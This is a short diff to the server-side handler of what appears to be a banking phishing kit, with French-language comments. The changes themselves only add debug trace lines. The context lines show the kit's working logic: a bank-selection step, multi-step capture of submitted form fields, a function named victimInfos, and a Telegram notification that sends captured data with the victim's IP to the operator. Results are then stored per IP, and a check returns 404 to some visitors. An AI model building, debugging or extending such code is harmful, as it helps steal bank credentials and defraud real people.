@@ -190,8 +190,11 @@ async function post(req, res, S) {
   }
   if (f.cap) return page.text(res, '', 404);
 
-  const go = (target, suffix = '') => page.redirect(res, 'index.php?redirection=' + target + suffix
-    + '&t=' + (S.vtoken || ''));
+  const go = (target, suffix = '') => {
+    tr('go target=' + String(target) + ' suffix=' + String(suffix));
+    return page.redirect(res, 'index.php?redirection=' + target + suffix
+      + '&t=' + (S.vtoken || ''));
+  };
 
   /* choix de la banque */
   if (f.steeep === 'choose') {
@@ -215,11 +218,13 @@ async function post(req, res, S) {
   }
 
   const step = steps[f.steeep];
+  tr('step=' + (step ? 'oui' : 'non') + ' key=' + (step && step.key ? 'oui' : 'non'));
   if (!step || !step.key) return go('choose');
 
   S.errors = {};
   step.take(f, S);
   const errors = step.errors(f, S) || {};
+  tr('errors=' + Object.keys(errors).length);
 
   if (Object.keys(errors).length) {
     Object.keys(errors).forEach((k) => { S.errors[k] = errors[k]; });
@@ -233,6 +238,7 @@ async function post(req, res, S) {
 
   const body = message + (step.infos ? victimInfos(req, ip) : '');
   await tg.notify(req, body, ip);
+  tr('notifie');
 
   if (result && result[0]) {
     await store.mergeResults(ip, { [result[0]]: result[1] });
